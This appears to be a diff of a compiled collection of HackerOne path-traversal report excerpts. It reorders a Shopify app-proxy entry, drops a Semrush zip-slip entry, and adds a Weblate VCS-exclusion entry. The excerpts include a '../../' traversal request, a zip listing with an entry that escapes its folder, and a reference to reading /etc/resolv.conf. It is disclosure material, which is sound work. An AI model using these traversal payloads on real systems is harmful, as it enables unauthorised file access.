@@ -1067,28 +1067,6 @@ COPY poc.rb .
 CMD ["ruby", "poc.rb"]
 ```
 
-## #869888 Path Traversal in App Proxy — shopify — - — Path Traversal
-Source: `hackerone/reports/2020/869888.md` (https://hackerone.com/reports/869888)
-
-```
-GET /apps/ss/b.php/../../?shop=a&Shop=asd HTTP/1.1
-Host: ███████
-User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:75.0) Gecko/20100101 Firefox/75.0
-Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
-Accept-Language: en-US,en;q=0.5
-Accept-Encoding: gzip, deflate
-Upgrade-Insecure-Requests: 1
-```
-
-```
-	<head>
-<meta name=dropbox-domain-verification content=4yyz8tdqnx1e />
-</head>
-
-
-<body>hi</body>
-```
-
 ## #3678395 Path Traversal in mbstream Extract — mariadb — - — Path Traversal
 Source: `hackerone/reports/2026/3678395.md` (https://hackerone.com/reports/3678395)
 
@@ -1156,6 +1134,28 @@ with open(sys.argv[3], 'wb') as f:
 print('wrote', sys.argv[3])
 ```
 
+## #869888 Path Traversal in App Proxy — shopify — - — Path Traversal
+Source: `hackerone/reports/2020/869888.md` (https://hackerone.com/reports/869888)
+
+```
+GET /apps/ss/b.php/../../?shop=a&Shop=asd HTTP/1.1
+Host: ███████
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:75.0) Gecko/20100101 Firefox/75.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Upgrade-Insecure-Requests: 1
+```
+
+```
+	<head>
+<meta name=dropbox-domain-verification content=4yyz8tdqnx1e />
+</head>
+
+
+<body>hi</body>
+```
+
 ## #3408126 Directory Traversal Vulnerability in cURL via Content-Disposition Header Processing — curl — - — Path Traversal
 Source: `hackerone/reports/2025/3408126.md` (https://hackerone.com/reports/3408126)
 
@@ -1193,26 +1193,21 @@ Grafana config file
 3. File Read server  /etc/resolv.conf  :
 ```
 
-## #316713 Ad Builder Display Ads Path Traversal — semrush — - — Path Traversal
-Source: `hackerone/reports/2020/316713.md` (https://hackerone.com/reports/316713)
+## #4037976 Incomplete VCS metadata exclusion: `.svn` / `.bzr` bypass CVE-2026-61792 due to missing `VCS_METADATA_DIRS` entries. — weblate — - — Path Traversal
+Source: `hackerone/reports/2026/4037976.md` (https://hackerone.com/reports/4037976)
 
 ```
-Zip file path    Extracted file path
-data.csv      => /██████/█████/ab_███████_1246354_displayAds.tmp.unpack/data.csv
-words.csv     => /████████/████/ab_███_1246354_displayAds.tmp.unpack/words.csv
-../1.png      => /█████████/███/1.png
+VCS_METADATA_DIRS = frozenset((".git", ".hg"))
 ```
 
 ```
-{"jsonrpc":"2.0","id":"1c46d1ff-7327-4be2-8b8f-69c1906fb71c","error":{"code":-32603,"message":"mkdir /███████/█████/ab_███_1246354_displayAds.tmp.unpack/link: not a directory"}}
+git clone https://github.com/WeblateOrg/weblate.git
+grep -n "VCS_METADATA_DIRS" weblate/utils/files.py
+# 36: VCS_METADATA_DIRS = frozenset((".git", ".hg"))
 ```
 
 ```
-$ zipinfo display-ads-deb.zip
-Archive:  display-ads-deb.zip
-Zip file size: 581 bytes, number of entries: 2
--rw-r--r--  3.0 unx      432 tx defN 18-Feb-16 07:35 data.csv
--rw-r--r--  3.0 unx       48 tx stor 18-Feb-15 18:28 words.csv
-2 files, 480 bytes uncompressed, 269 bytes compressed:  44.0%
+sed -n '105,115p' weblate/trans/component_copy.py
+# 109: ignore_vcs_metadata = shutil.ignore_patterns(".git", ".hg", ".svn", ".bzr")
 ```
 
